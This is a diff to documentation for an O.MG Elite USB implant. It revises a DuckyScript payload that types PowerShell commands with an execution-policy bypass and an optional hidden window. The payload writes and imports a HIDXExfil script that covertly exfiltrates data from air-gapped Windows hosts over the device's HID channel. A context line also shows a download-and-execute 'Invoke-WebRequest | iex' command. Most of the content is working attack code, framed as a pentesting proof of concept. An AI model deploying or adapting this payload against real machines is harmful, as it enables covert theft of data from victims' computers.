@@ -156,61 +156,41 @@ STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;gci | HIDXExfil
 Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. 
 
 ```
-REM       HIDX_Stealth_Link_TCP_Exfil_Airgapped
-REM       Version 1.0
+REM       HIDX_Stealth_Link_Exfiltration_PoC_Airgapped
+REM       Version 1.1
 REM       OS: Windows
-REM       Author: Wasabi
-REM       Requirements: Firmware Version 3.0 minimum, Activated HIDX
+REM       Author: 01ph0r13
+REM       Requirements: Firmware Version 3.0 minimum, waiting listener Activated HIDX
 
-REM       HID based exfiltration payload, executed directly in powershell.
+REM       HID based exfiltration via Powershell.
 
+REM Define Language Below
 DUCKY_LANG us
-FUNCTION WIN_WRITEFILE()
-DELAY 1000
-GUI r
-DELAY 1000
-STRINGLN cmd
-DELAY 1000
-STRINGLN del %USERPROFILE%\#VAR1
-STRINGLN notepad.exe&&exit
-DELAY 2000
-END_FUNCTION
 
-FUNCTION WIN_SAVEANDSTARTCMD()
-DELAY 2000
-CTRL s
-DELAY 2000
-ALT n
-DELAY 2000
-STRING %USERPROFILE%\#VAR1
-DELAY 2000
-ENTER
-DELAY 1000
-GUI r
-DELAY 500
-END_FUNCTION
+REM Name of the saved PowerShell script
+DEFINE #FILENAME win-hidexfil.ps1
+REM PowerShell WindowStyle - Normal,Minimized,Maximized or Hidden
+DEFINE #WINDOWSTYLE Normal
+REM USB Identifiers
+DEFINE #Vendor_ID D3C0
+DEFINE #Product_ID D34D
 
-DELAY 2000
-WIN_WRITEFILE(win-hidexfil.ps1)
+REM Description of the PoC
+FUNCTION Description()
 STRINGLN_BLOCK
 <#
 HIDXExfil.ps1
-Author: 01ph0r13 (@01p8or13)
+Author: 01phor13 (@01p8or13)
 Acknowledgements: spiceywasabi, rogandawes
 Required Dependencies: Activated HIDX on OMG Elite device
 #>
 
-function HIDXExfil {
 <#
 .DESCRIPTION
-A “low and slow” method of covert exfiltration meant to provide alternate 
-pentesting pathways beyond using the target host’s network interfaces or 
-mass storage.
-This POC will allow data exfiltration back to the O.MG’s flash storage or
-act as a proxy between the target host and another device, via the O.MG
-Device's built-in WiFi interface, which can allow you to receive data via listeners 
-like nc, netcat, or similar tools.
-This is a POC
+This is a POC.
+A "low and slow" method of covert exfiltration meant to provide alternate pentesting pathways beyond using the target host's network interfaces or mass storage.
+This POC will allow data exfiltration back to the O.MG's flash storage or act as a proxy between the target host and another device, 
+via the O.MG Device's built-in WiFi interface, which can allow you to receive data via listeners like nc, netcat, or similar tools.
 
 .PARAMETER Message
 Message which gets exfiltrated.
@@ -243,9 +223,48 @@ https://github.com/spiceywasabi
 https://github.com/rogandawes
 
 #Credits to Rogan for the idea of filehandle and device identification
-X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuffer
 #>
+END_STRINGLN
+END_FUNCTION
 
+REM Delete old PoC file, and start notepad to write the new one
+FUNCTION Clean_Start(#VAR1)
+DELAY 1000
+GUI r
+DELAY 1000
+STRINGLN powershell
+DELAY 1000
+STRINGLN Remove-Item $env:USERPROFILE\#VAR1
+DELAY 250
+STRINGLN notepad.exe;exit
+DELAY 2000
+END_FUNCTION
+
+REM Save PoC on disk in Userprofile folder
+FUNCTION Save_Payload(#VAR4)
+DELAY 2000
+CTRL w
+DELAY 2000
+ENTER
+DELAY 2000
+STRING %USERPROFILE%\#VAR4
+DELAY 2000
+ENTER
+END_FUNCTION
+
+REM Start a PowerShell with given WindowStyle and execute the PoC
+FUNCTION HIDXExfil_Execution(#VAR5, #VAR6)
+DELAY 1000
+GUI r
+DELAY 500
+STRINGLN powershell -WindowStyle #VAR6 -ep bypass 
+DELAY 1000
+STRINGLN Import-Module $env:USERPROFILE\#VAR5
+END_FUNCTION
+
+REM Define the Device via VID/PID
+FUNCTION Device_Definition(#VAR2, #VAR3)
+STRINGLN_BLOCK
     [cmdletbinding()]
     param(
         [Parameter(
@@ -256,15 +275,21 @@ X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuf
         [Parameter(Position = 1)]
             [ValidateNotNullOrEmpty()]
             [String]
-            $VendorID = "D3C0", #Default value
+            $VendorID = "#VAR2", #Default value:D3C0
 
         [Parameter(Position = 2)]
             [ValidateNotNullOrEmpty()]
             [String]
-            $ProductID = "D34D" # Default value
+            $ProductID = "#VAR3" #Default value:D34D
     )
 
     $omg = $VendorID + "&PID_" + $ProductID
+END_STRINGLN
+END_FUNCTION
+
+REM Get String for OMG device
+FUNCTION Get_OMGDevice()
+STRINGLN_BLOCK
     function Get-OMGDevice(){
         #Identify OMG device
         $devs = gwmi Win32_USBControllerDevice
@@ -277,8 +302,16 @@ X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuf
         }
 
         return $devicestring
+        #EICAR string & Amsi trigger
+        #X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* 
+        #AMSI Test Sample: 7e72c3ce-861b-4339-8740-0ac1484c1386
     }
+END_STRINGLN
+END_FUNCTION
 
+REM Sending message
+FUNCTION Sending_Message()
+STRINGLN_BLOCK
     function Send-Message {
         param(
             $fileHandle,
@@ -298,7 +331,12 @@ X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H* amsiscanbuf
         $filehandle.Write($bytes, 0, 65)
         }
     }
+END_STRINGLN
+END_FUNCTION
 
+REM Create Filehandle
+FUNCTION Create_Filehandle()
+STRINGLN_BLOCK
                 Add-Type -TypeDefinition @"
 using System;
 using System.IO;
@@ -315,6 +353,12 @@ namespace omg {
     }
 }
 "@
+END_STRINGLN
+END_FUNCTION
+
+REM Error handling and exfiltration
+FUNCTION Exfiltration_Process()
+STRINGLN_BLOCK
     try {
         $deviceString = Get-OMGDevice
 
@@ -330,7 +374,7 @@ namespace omg {
             return
         }
 
-        $payload = [System.Text.Encoding]::ASCII.GetBytes($Message + "`` `n")
+        $payload = [System.Text.Encoding]::ASCII.GetBytes($Message + "`n")
         Send-Message -fileHandle $fileHandle -payload $payload
 
     } catch {
@@ -342,20 +386,33 @@ namespace omg {
     }
 }
 END_STRINGLN
-WIN_SAVEANDSTARTCMD(win-hidexfil.ps1)
+END_FUNCTION
+
+
+Clean_Start(#FILENAME)
+DELAY 1000
+STRINGLN function HIDXExfil {
+Description()
+Device_Definition(#Vendor_ID, #Product_ID)
+Get_OMGDevice()
+Sending_Message()
+Create_Filehandle()
+Exfiltration_Process()
+Save_Payload(#FILENAME)
+HIDXExfil_Execution(#FILENAME, #WINDOWSTYLE)
 ```
 
 You may now run commands in PowerShell to exfil data at will.
 
-Initially you still must do the following once per session:
+Initially you still must do the following once per session, if not already done:
 
 ```powershell
 Import-Module $env:USERPROFILE\win-hidexfil.ps1"
 ```
 
-From there you can exfil data at will as in previous examples:
+From there you can exfiltrate data at will as in previous examples:
 
 
 ```powershell
-Get-ChildItem | HIDXExfil
+Echo "This is a test" | HIDXExfil
 ```
